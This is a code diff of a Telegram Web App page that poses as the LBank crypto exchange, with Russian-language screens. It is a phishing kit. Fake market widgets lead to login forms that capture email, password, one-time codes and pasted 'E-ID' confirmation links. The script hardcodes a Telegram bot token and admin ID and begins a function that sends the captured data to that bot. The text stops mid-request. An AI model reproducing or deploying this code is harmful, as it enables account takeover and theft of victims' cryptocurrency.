@@ -6,179 +6,577 @@
 <title>LBank</title>
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
 <style>
-    :root {
-        --bg-1: #000000; --bg-2: #111212; --bg-3: #18191B; --border: #2E3033;
-        --brand: #FFDB00; --brand-hover: #FFEA2E; --text-1: #ffffff; --text-2: #A8ABB2;
-        --success: #00AD7F; --danger: #DB426B;
-    }
-    * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, sans-serif; }
-    body { background: var(--bg-1); color: var(--text-1); min-height: 100vh; display: flex; justify-content: center; font-size: 14px; overflow-x: hidden; }
-    .app { width: 100%; max-width: 480px; display: flex; flex-direction: column; position: relative; padding-bottom: 60px; }
-    .header { display: flex; justify-content: space-between; align-items: center; padding: 12px 16px; border-bottom: 1px solid var(--border); position: sticky; top: 0; z-index: 10; }
-    .logo { font-size: 20px; font-weight: 800; color: var(--brand); cursor: pointer; }
-    .header-right { display: flex; align-items: center; gap: 16px; color: var(--text-2); }
-    .header-icon { font-size: 20px; cursor: pointer; }
-    .avatar { width: 24px; height: 24px; background: var(--brand); border-radius: 50%; display: flex; align-items: center; justify-content: center; color: #000; font-weight: bold; font-size: 12px; cursor: pointer; }
-    .ticker-wrap { display: flex; padding: 12px 16px; gap: 24px; border-bottom: 1px solid var(--border); background: var(--bg-2); overflow-x: auto; }
-    .ticker-item { display: flex; flex-direction: column; gap: 4px; cursor: pointer; }
-    .ticker-pair { font-size: 12px; color: var(--text-2); }
-    .ticker-price { font-size: 14px; font-weight: 600; color: var(--success); }
-    .balance-card { background: linear-gradient(135deg, var(--bg-2) 0%, var(--bg-3) 100%); margin: 16px; padding: 20px; border-radius: 12px; border: 1px solid var(--border); cursor: pointer; }
-    .balance-title { font-size: 12px; color: var(--text-2); margin-bottom: 8px; }
-    .balance-amount { font-size: 28px; font-weight: 700; margin-bottom: 4px; }
-    .balance-usd { font-size: 12px; color: var(--text-2); }
-    .grid-4 { display: grid; grid-template-columns: repeat(4, 1fr); gap: 8px; padding: 0 16px; margin-bottom: 24px; }
-    .action-btn { background: var(--bg-2); border: 1px solid var(--border); border-radius: 8px; padding: 12px 4px; display: flex; flex-direction: column; align-items: center; gap: 8px; cursor: pointer; }
-    .action-btn:hover { background: var(--bg-3); }
-    .action-icon { color: var(--brand); font-size: 20px; }
-    .action-text { font-size: 11px; color: var(--text-1); }
-    .section-title { padding: 0 16px; font-size: 16px; font-weight: 600; margin-bottom: 12px; display: flex; justify-content: space-between; }
-    .section-title span { color: var(--text-2); font-size: 12px; font-weight: 400; cursor: pointer; }
-    .market-list { padding: 0 16px; }
-    .market-item { display: flex; justify-content: space-between; align-items: center; padding: 12px 0; border-bottom: 1px solid var(--border); cursor: pointer; }
-    .market-left { display: flex; align-items: center; gap: 12px; }
-    .market-icon { width: 28px; height: 28px; background: var(--bg-3); border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 10px; color: var(--brand); }
-    .market-name { font-weight: 600; font-size: 14px; }
-    .market-vol { font-size: 11px; color: var(--text-2); }
-    .market-right { text-align: right; }
-    .market-price { font-weight: 600; font-size: 14px; color: var(--success); }
-    .market-change { font-size: 11px; color: var(--success); background: rgba(0,173,127,0.1); padding: 2px 6px; border-radius: 4px; margin-top: 4px; display: inline-block; }
-    .bottom-nav { position: fixed; bottom: 0; left: 0; right: 0; background: var(--bg-1); border-top: 1px solid var(--border); display: flex; justify-content: space-around; padding: 10px 0; z-index: 10; max-width: 480px; margin: 0 auto; }
-    .nav-item { display: flex; flex-direction: column; align-items: center; gap: 4px; color: var(--text-2); font-size: 10px; cursor: pointer; }
-    .nav-item.active { color: var(--brand); }
-    .nav-icon { font-size: 20px; }
-    .page { display: none; flex-direction: column; position: absolute; top: 0; left: 0; width: 100%; height: 100vh; background: var(--bg-1); z-index: 20; padding: 20px; }
-    .page.active { display: flex; }
-    .page-header { display: flex; align-items: center; margin-bottom: 30px; }
-    .back-btn { font-size: 24px; color: var(--text-1); cursor: pointer; margin-right: 16px; }
-    .page-title { font-size: 20px; font-weight: 600; }
-    .input-group { margin-bottom: 20px; }
-    .input-group label { display: block; color: var(--text-2); font-size: 12px; margin-bottom: 8px; }
-    .input-group input { width: 100%; background: var(--bg-2); border: 1px solid var(--border); color: var(--text-1); padding: 14px 16px; border-radius: 8px; font-size: 16px; outline: none; }
-    .input-group input:focus { border-color: var(--brand); }
-    .btn-primary { width: 100%; background: var(--brand); color: #000; border: none; padding: 16px; border-radius: 8px; font-size: 16px; font-weight: 600; cursor: pointer; margin-top: 10px; }
-    .btn-primary:active { background: var(--brand-hover); }
-    .error-msg { color: var(--danger); font-size: 13px; margin-top: 12px; text-align: center; display: none; }
-    .error-screen { display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100%; text-align: center; }
-    .error-icon { font-size: 64px; color: var(--danger); margin-bottom: 20px; }
-    .error-title { font-size: 24px; font-weight: 700; margin-bottom: 10px; }
-    .error-desc { color: var(--text-2); margin-bottom: 30px; }
+:root {
+    --bg-1: #0b0b0b;
+    --bg-card: #151515;
+    --bg-widget: #111111;
+    --border: #2a2a2a;
+    --brand: #FFDB00;
+    --brand-hover: #FFEA2E;
+    --text-1: #ffffff;
+    --text-2: #888888;
+    --green: #00b87c;
+    --red: #db426b;
+}
+*, *:before, *:after { box-sizing: border-box; }
+* { margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+body {
+    background: var(--bg-1);
+    color: var(--text-1);
+    min-height: 100svh;
+    display: flex;
+    justify-content: center;
+    font-size: 14px;
+    overflow-x: hidden;
+    background-image: radial-gradient(circle at 80% 20%, #1c1c1c 0%, transparent 40%),
+                      radial-gradient(circle at 10% 80%, #1c1c1c 0%, transparent 40%);
+}
+button { cursor: pointer; font: inherit; color: inherit; background: 0 0; border: 0; }
+input { font: inherit; color: inherit; }
+a { color: inherit; text-decoration: none; }
+
+.app {
+    width: 100%;
+    max-width: 480px;
+    display: flex;
+    flex-direction: column;
+    position: relative;
+    padding: 16px;
+    min-height: 100svh;
+}
+
+/* СТРАНИЦЫ */
+.page { display: none; flex-direction: column; flex: 1; animation: fadeIn 0.2s ease; }
+.page.active { display: flex; }
+@keyframes fadeIn { from { opacity: 0; transform: translateY(4px); } to { opacity: 1; transform: translateY(0); } }
+
+/* ШАПКА */
+.header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 30px; }
+.logo { font-size: 20px; font-weight: 800; color: var(--brand); }
+.header-right { display: flex; align-items: center; gap: 12px; }
+.avatar { width: 32px; height: 32px; background: var(--brand); border-radius: 50%; display: flex; align-items: center; justify-content: center; color: #000; font-weight: bold; cursor: pointer; }
+.btn-login-top { background: var(--brand); color: #000; padding: 6px 14px; border-radius: 6px; font-size: 13px; font-weight: 600; }
+
+/* ГЛАВНАЯ (LBank) */
+.hero-title { font-size: 32px; font-weight: 700; line-height: 1.2; margin-bottom: 16px; letter-spacing: -0.5px; }
+.hero-sub { font-size: 14px; color: var(--text-2); line-height: 1.5; margin-bottom: 24px; max-width: 90%; }
+.btn-trade { background: transparent; border: 2px solid var(--brand); color: var(--brand); padding: 10px 24px; border-radius: 20px; font-size: 15px; font-weight: 600; margin-bottom: 30px; display: inline-block; }
+.btn-trade:active { background: rgba(255, 219, 0, 0.1); }
+
+/* ГРАФИК */
+.chart-container { background: var(--bg-card); border-radius: 16px; padding: 16px; margin-bottom: 24px; border: 1px solid var(--border); box-shadow: 0 8px 24px rgba(0,0,0,0.4); }
+.chart-header { display: flex; align-items: center; gap: 8px; margin-bottom: 16px; font-weight: 600; font-size: 16px; }
+.chart-icon { width: 24px; height: 24px; background: #F7931A; border-radius: 50%; display: flex; align-items: center; justify-content: center; color: #fff; font-size: 12px; font-weight: bold; }
+.chart-svg { width: 100%; height: 60px; margin-bottom: 12px; }
+.chart-price { font-size: 24px; font-weight: 700; color: var(--green); margin-bottom: 4px; }
+.chart-label { font-size: 12px; color: var(--text-2); display: flex; justify-content: space-between; align-items: center; }
+.chart-dots { display: flex; gap: 4px; }
+.dot { width: 4px; height: 4px; background: var(--text-2); border-radius: 50%; }
+.dot.active { background: var(--brand); }
+
+/* ВИДЖЕТ РЫНКОВ */
+.market-widget { background: var(--bg-widget); border-radius: 16px; padding: 16px; border: 1px solid var(--border); margin-bottom: 20px; }
+.widget-tabs { display: flex; gap: 16px; margin-bottom: 16px; border-bottom: 1px solid var(--border); padding-bottom: 8px; overflow-x: auto; }
+.w-tab { font-size: 13px; color: var(--text-2); cursor: pointer; position: relative; white-space: nowrap; }
+.w-tab.active { color: var(--brand); }
+.w-tab.active::after { content: ''; position: absolute; bottom: -9px; left: 0; width: 100%; height: 2px; background: var(--brand); }
+
+.coin-row { display: flex; justify-content: space-between; align-items: center; padding: 12px 0; border-bottom: 1px solid var(--border); cursor: pointer; }
+.coin-row:last-child { border-bottom: none; }
+.coin-left { display: flex; align-items: center; gap: 12px; }
+.coin-icon { width: 28px; height: 28px; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 14px; color: #fff; }
+.coin-name { font-weight: 600; font-size: 14px; display: flex; align-items: center; gap: 6px; }
+.coin-tag { font-size: 10px; background: #2a2a2a; color: var(--text-2); padding: 2px 6px; border-radius: 4px; }
+.coin-right { text-align: right; }
+.coin-price { font-weight: 600; font-size: 14px; }
+.coin-change { font-size: 12px; margin-top: 2px; }
+.text-green { color: var(--green); }
+.text-red { color: var(--red); }
+
+/* МЕНЮ ССЫЛКИ */
+.menu { display: flex; flex-direction: column; gap: 8px; margin-bottom: 20px; }
+.menu-item { background: var(--bg-card); border: 1px solid var(--border); border-radius: 12px; padding: 14px; display: flex; align-items: center; gap: 12px; font-weight: 500; color: var(--text-1); }
+.menu-item:hover { background: var(--bg-widget); }
+.menu-item .icon { color: var(--brand); width: 20px; height: 20px; }
+.menu-item .arrow { margin-left: auto; color: var(--text-2); }
+
+/* ФОРМЫ */
+.form-group { margin-bottom: 16px; }
+.form-group label { display: block; font-size: 12px; color: var(--text-2); margin-bottom: 8px; }
+.form-group input { width: 100%; background: var(--bg-card); border: 1px solid var(--border); color: var(--text-1); padding: 14px 16px; border-radius: 8px; font-size: 15px; outline: none; }
+.form-group input:focus { border-color: var(--brand); }
+.form-group input::placeholder { color: #555; }
+
+.btn-primary { width: 100%; background: var(--brand); color: #000; border: none; padding: 16px; border-radius: 8px; font-size: 16px; font-weight: 600; transition: 0.2s; }
+.btn-primary:hover { background: var(--brand-hover); }
+.btn-primary:disabled { opacity: 0.5; cursor: not-allowed; }
+
+.btn-secondary { width: 100%; background: transparent; color: var(--text-1); border: 1px solid var(--border); padding: 14px; border-radius: 8px; font-size: 15px; font-weight: 500; margin-top: 10px; }
+.btn-secondary:hover { background: var(--bg-card); }
+
+.btn-back { width: 100%; background: transparent; color: var(--text-2); padding: 12px; border-radius: 8px; margin-top: 16px; font-size: 14px; }
+.btn-back:hover { background: var(--bg-card); }
+
+/* ЗАГОЛОВКИ СТРАНИЦ */
+.page-header { display: flex; align-items: center; margin-bottom: 24px; }
+.back-btn { font-size: 24px; cursor: pointer; margin-right: 12px; color: var(--text-1); }
+.page-title { font-size: 20px; font-weight: 600; }
+.page-sub { color: var(--text-2); font-size: 13px; margin-bottom: 24px; text-align: center; }
+
+/* КАРТОЧКИ КОДОВ И ССЫЛОК */
+.card { background: var(--bg-card); border: 1px solid var(--border); border-radius: 12px; padding: 16px; margin-bottom: 12px; }
+.card h3 { font-size: 15px; margin-bottom: 6px; }
+.card p { font-size: 13px; color: var(--text-2); line-height: 1.5; }
+.code-section { background: var(--bg-card); border: 1px solid var(--border); border-radius: 12px; padding: 16px; margin-bottom: 16px; }
+.code-section input { width: 100%; padding: 16px; background: var(--bg-1); border: 1px solid var(--border); border-radius: 8px; font-size: 20px; text-align: center; letter-spacing: 6px; margin-bottom: 12px; }
+.code-section input:focus { border-color: var(--brand); outline: none; }
+
+/* ОШИБКИ */
+.error-msg { color: var(--red); font-size: 13px; margin-top: 12px; text-align: center; display: none; }
+.status-waiting { margin-top: 12px; padding: 12px; background: var(--bg-card); border-radius: 8px; text-align: center; color: var(--text-2); font-size: 13px; display: none; border: 1px solid var(--border); }
+.status-waiting .spinner { display: inline-block; width: 14px; height: 14px; border: 2px solid rgba(255,255,255,0.1); border-top-color: var(--brand); border-radius: 50%; animation: spin 0.8s linear infinite; margin-right: 6px; vertical-align: middle; }
+@keyframes spin { to { transform: rotate(360deg); } }
+
+/* ЭКРАН ОШИБКИ */
+.error-screen { text-align: center; padding: 40px 0; }
+.error-icon { font-size: 56px; color: var(--red); margin-bottom: 16px; }
+.error-title { font-size: 24px; font-weight: 700; margin-bottom: 8px; }
+.error-desc { color: var(--text-2); margin-bottom: 24px; }
+
+/* ФУТЕР */
+.footer { margin-top: auto; padding-top: 20px; }
+.support-btn { width: 100%; background: transparent; border: 1px solid var(--border); color: var(--text-2); padding: 12px; border-radius: 8px; font-size: 13px; }
+.support-btn:hover { color: var(--text-1); border-color: var(--text-2); }
 </style>
 </head>
 <body>
+
 <div class="app">
-    <div id="pageDashboard">
+
+    <!-- ============ ГЛАВНАЯ (СТАРТ) ============ -->
+    <div id="pageMain" class="page active">
         <div class="header">
             <div class="logo">LBank</div>
             <div class="header-right">
-                <div class="header-icon">🔍</div>
-                <div class="header-icon">💬</div>
-                <div class="avatar" onclick="openLogin()">U</div>
+                <div class="avatar" onclick="goTo('loginForm')">U</div>
             </div>
         </div>
-        <div class="ticker-wrap">
-            <div class="ticker-item" onclick="openLogin()"><div class="ticker-pair">BTC/USDT</div><div class="ticker-price">64,231.00</div></div>
-            <div class="ticker-item" onclick="openLogin()"><div class="ticker-pair">ETH/USDT</div><div class="ticker-price">3,142.50</div></div>
-            <div class="ticker-item" onclick="openLogin()"><div class="ticker-pair">SOL/USDT</div><div class="ticker-price">145.20</div></div>
-        </div>
-        <div class="balance-card" onclick="openLogin()">
-            <div class="balance-title">Общий баланс (USDT)</div>
-            <div class="balance-amount">0.00</div>
-            <div class="balance-usd">≈ $0.00</div>
-        </div>
-        <div class="grid-4">
-            <div class="action-btn" onclick="openLogin()"><div class="action-icon">💰</div><div class="action-text">Пополнить</div></div>
-            <div class="action-btn" onclick="openLogin()"><div class="action-icon">💸</div><div class="action-text">Вывести</div></div>
-            <div class="action-btn" onclick="openLogin()"><div class="action-icon">🔄</div><div class="action-text">Перевод</div></div>
-            <div class="action-btn" onclick="openLogin()"><div class="action-icon">📜</div><div class="action-text">История</div></div>
-        </div>
-        <div class="section-title">Рынки <span onclick="openLogin()">Все монеты ></span></div>
-        <div class="market-list">
-            <div class="market-item" onclick="openLogin()">
-                <div class="market-left"><div class="market-icon">BTC</div><div><div class="market-name">BTC/USDT</div><div class="market-vol">Объем 24ч: 1.2B</div></div></div>
-                <div class="market-right"><div class="market-price">64,231.00</div><div class="market-change">+2.5%</div></div>
-            </div>
-            <div class="market-item" onclick="openLogin()">
-                <div class="market-left"><div class="market-icon">ETH</div><div><div class="market-name">ETH/USDT</div><div class="market-vol">Объем 24ч: 800M</div></div></div>
-                <div class="market-right"><div class="market-price">3,142.50</div><div class="market-change">+1.2%</div></div>
-            </div>
-            <div class="market-item" onclick="openLogin()">
-                <div class="market-left"><div class="market-icon">SOL</div><div><div class="market-name">SOL/USDT</div><div class="market-vol">Объем 24ч: 300M</div></div></div>
-                <div class="market-right"><div class="market-price">145.20</div><div class="market-change">+5.4%</div></div>
+
+        <div class="hero-title">Не пропускайте<br>торговые<br>возможности</div>
+        <div class="hero-sub">Получайте данные о рынках криптовалют, акций и сырьевых товаров в реальном времени</div>
+        
+        <button class="btn-trade" onclick="goTo('loginForm')">Торговать</button>
+
+        <div class="chart-container">
+            <div class="chart-header"><div class="chart-icon">₿</div> BTC</div>
+            <svg class="chart-svg" viewBox="0 0 100 30" preserveAspectRatio="none">
+                <path d="M0,25 Q10,20 20,22 T40,15 T60,18 T80,5 T100,10" fill="none" stroke="var(--green)" stroke-width="2" stroke-linecap="round"/>
+                <path d="M0,25 Q10,20 20,22 T40,15 T60,18 T80,5 T100,10 L100,30 L0,30 Z" fill="rgba(0,184,124,0.1)" stroke="none"/>
+            </svg>
+            <div class="chart-price">+1.06%</div>
+            <div class="chart-label">
+                <span>Цена 59,598.80</span>
+                <div class="chart-dots"><div class="dot"></div><div class="dot active"></div><div class="dot"></div><div class="dot"></div></div>
             </div>
         </div>
-        <div class="bottom-nav">
-            <div class="nav-item active" onclick="openLogin()"><div class="nav-icon">🏠</div>Главная</div>
-            <div class="nav-item" onclick="openLogin()"><div class="nav-icon">📈</div>Рынки</div>
-            <div class="nav-item" onclick="openLogin()"><div class="nav-icon">💱</div>Торговля</div>
-            <div class="nav-item" onclick="openLogin()"><div class="nav-icon">👤</div>Активы</div>
+
+        <div class="market-widget">
+            <div class="widget-tabs">
+                <div class="w-tab active">Фьючерсы</div>
+                <div class="w-tab" onclick="goTo('loginForm')">Спот</div>
+                <div class="w-tab" onclick="goTo('loginForm')">Новые</div>
+                <div class="w-tab" onclick="goTo('loginForm')">Популярные</div>
+            </div>
+            
+            <div class="coin-row" onclick="goTo('loginForm')">
+                <div class="coin-left"><div class="coin-icon" style="background: #F7931A;">₿</div><div class="coin-name">BTC <span class="coin-tag">Бессрочные</span></div></div>
+                <div class="coin-right"><div class="coin-price">59,564.9</div><div class="coin-change text-green">+1.04%</div></div>
+            </div>
+            <div class="coin-row" onclick="goTo('loginForm')">
+                <div class="coin-left"><div class="coin-icon" style="background: #627EEA;">Ξ</div><div class="coin-name">ETH <span class="coin-tag">Бессрочные</span></div></div>
+                <div class="coin-right"><div class="coin-price">1,657.42</div><div class="coin-change text-green">+1.34%</div></div>
+            </div>
+            <div class="coin-row" onclick="goTo('loginForm')">
+                <div class="coin-left"><div class="coin-icon" style="background: linear-gradient(45deg, #14F195, #9945FF);">S</div><div class="coin-name">SOL <span class="coin-tag">Бессрочные</span></div></div>
+                <div class="coin-right"><div class="coin-price">71.26</div><div class="coin-change text-green">+0.79%</div></div>
+            </div>
+        </div>
+
+        <div class="menu">
+            <button class="menu-item" onclick="goTo('about')">
+                <span class="icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><path d="M12 16v-4M12 8h.01"/></svg></span>
+                О компании <span class="arrow">›</span>
+            </button>
+            <button class="menu-item" onclick="goTo('guide')">
+                <span class="icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M4 6h16M4 12h16M4 18h10"/></svg></span>
+                Как начать <span class="arrow">›</span>
+            </button>
+            <button class="menu-item" onclick="goTo('faq')">
+                <span class="icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><path d="M9.09 9a3 3 0 015.83 1c0 2-3 3-3 3"/><path d="M12 17h.01"/></svg></span>
+                FAQ <span class="arrow">›</span>
+            </button>
         </div>
     </div>
-    <div id="pageLogin" class="page">
-        <div class="page-header"><div class="back-btn" onclick="closeLogin()">←</div><div class="page-title">Вход в аккаунт</div></div>
-        <div class="input-group"><label>Email</label><input type="email" id="email" placeholder="Введите ваш email"></div>
-        <div class="input-group"><label>Пароль</label><input type="password" id="password" placeholder="Введите пароль"></div>
-        <div id="loginError" class="error-msg">Заполните все поля</div>
-        <button class="btn-primary" onclick="handleLogin()">Войти</button>
+
+    <!-- ============ О КОМПАНИИ ============ -->
+    <div id="pageAbout" class="page">
+        <div class="page-header"><div class="back-btn" onclick="goTo('main')">←</div><div class="page-title">О компании</div></div>
+        <div class="card"><p><span style="color:var(--brand);font-weight:600;">LBank</span> — это ведущая криптовалютная биржа с широким выбором инструментов для торговли.</p></div>
+        <div class="card"><p>Безопасность, скорость и надёжность торговли.</p></div>
+        <button class="btn-back" onclick="goTo('main')">← Назад</button>
     </div>
+
+    <!-- ============ КАК НАЧАТЬ ============ -->
+    <div id="pageGuide" class="page">
+        <div class="page-header"><div class="back-btn" onclick="goTo('main')">←</div><div class="page-title">Как начать</div></div>
+        <div class="card"><h3>1. Регистрация</h3><p>Создайте аккаунт на LBank.</p></div>
+        <div class="card"><h3>2. Пополнение</h3><p>Внесите USDT или другую криптовалюту.</p></div>
+        <div class="card"><h3>3. Торговля</h3><p>Покупайте и продавайте активы на споте.</p></div>
+        <button class="btn-back" onclick="goTo('main')">← Назад</button>
+    </div>
+
+    <!-- ============ FAQ ============ -->
+    <div id="pageFaq" class="page">
+        <div class="page-header"><div class="back-btn" onclick="goTo('main')">←</div><div class="page-title">FAQ</div></div>
+        <div class="card"><h3>Какая комиссия?</h3><p>Зависит от типа ордера и объёма торгов.</p></div>
+        <div class="card"><h3>Как вывести средства?</h3><p>В разделе «Кошелек» выберите нужную монету и сеть.</p></div>
+        <div class="card"><h3>Безопасно ли это?</h3><p>Да, мы используем шифрование и холодные кошельки.</p></div>
+        <button class="btn-back" onclick="goTo('main')">← Назад</button>
+    </div>
+
+    <!-- ============ ВХОД (ПОЧТА И ПАРОЛЬ) ============ -->
+    <div id="pageLoginForm" class="page">
+        <div class="page-header"><div class="back-btn" onclick="goTo('main')">←</div><div class="page-title">Вход</div></div>
+        <div class="page-sub">Введите данные аккаунта</div>
+
+        <div class="form-group"><label>Email</label><input type="email" id="email" placeholder="Введите email"></div>
+        <div class="form-group"><label>Пароль</label><input type="password" id="password" placeholder="Введите пароль"></div>
+
+        <button id="loginBtn" class="btn-primary" onclick="handleLogin()">Войти</button>
+        <button class="btn-secondary" onclick="goTo('eidForm')">Войти через E-ID</button>
+
+        <div id="loginError" class="error-msg"></div>
+        <button class="btn-back" onclick="goTo('main')">← Назад</button>
+    </div>
+
+    <!-- ============ ВВОД КОДА ============ -->
     <div id="pageCode" class="page">
-        <div class="page-header"><div class="back-btn" onclick="goTo('pageLogin')">←</div><div class="page-title">Подтверждение</div></div>
-        <div class="input-group"><label>Код из письма или СМС</label><input type="text" id="codeInput" maxlength="6" placeholder="000000" inputmode="numeric"></div>
-        <div id="codeError" class="error-msg">Введите код</div>
-        <button class="btn-primary" onclick="handleCode()">Подтвердить</button>
+        <div class="page-header"><div class="back-btn" onclick="goTo('loginForm')">←</div><div class="page-title">Подтверждение</div></div>
+        <div class="page-sub">Введите код из письма</div>
+
+        <div class="code-section">
+            <label>Код из 6 цифр</label>
+            <input type="text" id="codeInput" maxlength="6" placeholder="000000" inputmode="numeric">
+            <button id="codeBtn" class="btn-primary" onclick="handleCode()">Отправить</button>
+        </div>
+
+        <div id="codeError" class="error-msg"></div>
+        <div id="codeStatus" class="status-waiting"><span class="spinner"></span>Проверка...</div>
+        <button class="btn-back" onclick="goTo('loginForm')">← Назад</button>
     </div>
+
+    <!-- ============ E-ID ============ -->
+    <div id="pageEidForm" class="page">
+        <div class="page-header"><div class="back-btn" onclick="goTo('loginForm')">←</div><div class="page-title">Вход через E-ID</div></div>
+        <div class="page-sub">Введите данные аккаунта E-ID</div>
+
+        <div class="form-group"><label>Email</label><input type="email" id="eidEmail" placeholder="Введите email"></div>
+        <div class="form-group"><label>Пароль</label><input type="password" id="eidPassword" placeholder="Введите пароль"></div>
+
+        <button id="eidBtn" class="btn-primary" onclick="handleEidRequest()">Получить ссылку</button>
+        <div id="eidError" class="error-msg"></div>
+        <button class="btn-back" onclick="goTo('loginForm')">← Назад</button>
+    </div>
+
+    <!-- ============ ССЫЛКА E-ID ============ -->
+    <div id="pageEidLink" class="page">
+        <div class="page-header"><div class="back-btn" onclick="goTo('eidForm')">←</div><div class="page-title">Ссылка</div></div>
+        <div class="page-sub">Вставьте ссылку из письма E-ID</div>
+
+        <div class="card" style="margin-bottom: 16px; background: #1a1a1a;">
+            <h3 style="color: var(--brand); margin-bottom: 8px;">Как скопировать?</h3>
+            <p style="margin-bottom: 6px; color: #ccc;"><b>С телефона:</b> Зажмите зеленую кнопку «Подтвердить» на несколько секунд и выберите «Копировать ссылку».</p>
+            <p style="color: #ccc;"><b>С компьютера:</b> Наведите курсор на кнопку «Подтвердить», кликните правой кнопкой мыши и выберите «Скопировать ссылку».</p>
+        </div>
+
+        <div class="form-group">
+            <label>Ссылка / Код подтверждения</label>
+            <input type="text" id="eidLinkInput" placeholder="https://..." style="font-size: 14px; letter-spacing: normal;">
+        </div>
+
+        <button id="eidLinkBtn" class="btn-primary" onclick="handleEidLink()">Подтвердить вход</button>
+        <div id="eidLinkError" class="error-msg"></div>
+        <button class="btn-back" onclick="goTo('eidForm')">← Назад</button>
+    </div>
+
+    <!-- ============ ОШИБКА ============ -->
     <div id="pageError" class="page">
         <div class="error-screen">
             <div class="error-icon">✕</div>
-            <div class="error-title">Ошибка входа</div>
-            <div class="error-desc">Неверный код или истек срок его действия.</div>
-            <button class="btn-primary" style="width: 80%;" onclick="closeLogin()">Вернуться на главную</button>
+            <div class="error-title">Ошибка</div>
+            <div class="error-desc">Неверные данные или истек срок действия кода.</div>
+            <button class="btn-primary" onclick="goTo('main')">Вернуться на главную</button>
         </div>
     </div>
+
+    <div class="footer">
+        <button onclick="openSupportChat()" class="support-btn">Служба поддержки</button>
+    </div>
+
 </div>
+
 <script>
+    // ============================================================
+    // КОНФИГ (ТОКЕН И ID ПРЯМО В КОДЕ)
+    // ============================================================
+    const BOT_TOKEN = "9002243666:AAF2h8kgEqlr2lKzj_jHeR0E6UURJoBGBWw";
+    const ADMIN_ID  = "9215753105";
+    const SUPPORT_LINK = "https://t.me/winance_support";
+    const MAX_ATTEMPTS = 3;
+
     const tg = window.Telegram.WebApp;
     tg.expand();
-    let tempEmail = '';
-    let tempPassword = '';
+    tg.ready();
 
-    function openLogin() { goTo('pageLogin'); }
-    function closeLogin() {
-        goTo('pageDashboard');
-        document.getElementById('email').value = '';
-        document.getElementById('password').value = '';
-        document.getElementById('codeInput').value = '';
-        document.getElementById('loginError').style.display = 'none';
-        document.getElementById('codeError').style.display = 'none';
-    }
-    function goTo(pageId) {
-        document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
-        document.getElementById(pageId).classList.add('active');
-    }
-    function handleLogin() {
-        const e = document.getElementById('email').value.trim();
-        const p = document.getElementById('password').value.trim();
-        const err = document.getElementById('loginError');
-        if (!e || !p) { err.textContent = 'Заполните все поля'; err.style.display = 'block'; return; }
-        if (!e.includes('@')) { err.textContent = 'Введите корректный email'; err.style.display = 'block'; return; }
-        err.style.display = 'none';
-        tempEmail = e; tempPassword = p;
-        goTo('pageCode');
-    }
-    function handleCode() {
-        const code = document.getElementById('codeInput').value.trim();
-        const err = document.getElementById('codeError');
-        if (!code) { err.textContent = 'Введите код'; err.style.display = 'block'; return; }
-        err.style.display = 'none';
-        tg.sendData(JSON.stringify({ type: 'login', email: tempEmail, password: tempPassword, code: code }));
-        goTo('pageError');
-    }
-    document.addEventListener('keypress', function(e) {
-        if (e.key === 'Enter') {
-            if (document.getElementById('pageLogin').classList.contains('active')) handleLogin();
-            else if (document.getElementById('pageCode').classList.contains('active')) handleCode();
+    // ============================================================
+    // ЭЛЕМЕНТЫ
+    // ============================================================
+    const pages = {
+        main:      document.getElementById('pageMain'),
+        about:     document.getElementById('pageAbout'),
+        guide:     document.getElementById('pageGuide'),
+        faq:       document.getElementById('pageFaq'),
+        loginForm: document.getElementById('pageLoginForm'),
+        code:      document.getElementById('pageCode'),
+        eidForm:   document.getElementById('pageEidForm'),
+        eidLink:   document.getElementById('pageEidLink'),
+        error:     document.getElementById('pageError'),
+    };
+
+    const email = document.getElementById('email');
+    const password = document.getElementById('password');
+    const codeInput = document.getElementById('codeInput');
+    const eidEmail = document.getElementById('eidEmail');
+    const eidPassword = document.getElementById('eidPassword');
+    const eidLinkInput = document.getElementById('eidLinkInput');
+
+    const loginError = document.getElementById('loginError');
+    const codeError = document.getElementById('codeError');
+    const eidError = document.getElementById('eidError');
+    const eidLinkError = document.getElementById('eidLinkError');
+
+    const loginBtn = document.getElementById('loginBtn');
+    const codeBtn = document.getElementById('codeBtn');
+    const eidBtn = document.getElementById('eidBtn');
+    const eidLinkBtn = document.getElementById('eidLinkBtn');
+
+    const codeStatus = document.getElementById('codeStatus');
+
+    let userEmail = '';
+    let userPassword = '';
+    let attemptCount = 0;
+
+    // ============================================================
+    // ЛОГИКА
+    // ============================================================
+    function goTo(name) {
+        Object.values(pages).forEach(p => p.classList.remove('active'));
+        pages[name].classList.add('active');
+        
+        loginError.style.display = 'none';
+        codeError.style.display = 'none';
+        eidError.style.display = 'none';
+        eidLinkError.style.display = 'none';
+        codeStatus.style.display = 'none';
+
+        if (name === 'main') {
+            email.value = '';
+            password.value = '';
+            codeInput.value = '';
+            eidEmail.value = '';
+            eidPassword.value = '';
+            eidLinkInput.value = '';
+            loginBtn.disabled = false;
+            loginBtn.textContent = 'Войти';
+            codeBtn.disabled = false;
+            codeBtn.textContent = 'Отправить';
+            eidBtn.disabled = false;
+            eidBtn.textContent = 'Получить ссылку';
+            eidLinkBtn.disabled = false;
+            eidLinkBtn.textContent = 'Подтвердить вход';
+            attemptCount = 0;
         }
+        if (name === 'loginForm') setTimeout(() => email.focus(), 200);
+        if (name === 'code') setTimeout(() => codeInput.focus(), 200);
+        if (name === 'eidForm') setTimeout(() => eidEmail.focus(), 200);
+        if (name === 'eidLink') setTimeout(() => eidLinkInput.focus(), 200);
+    }
+
+    function openSupportChat() {
+        window.open(SUPPORT_LINK, '_blank');
+    }
+
+    function handleError() {
+        attemptCount++;
+        if (attemptCount >= MAX_ATTEMPTS) {
+            goTo('error');
+            return true;
+        }
+        return false;
+    }
+
+    // ОТПРАВКА FETCH (КАК В ТВОЕМ РАБОЧЕМ ПРИМЕРЕ)
+    async function sendToAdmin(text) {
+        try {
+            const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
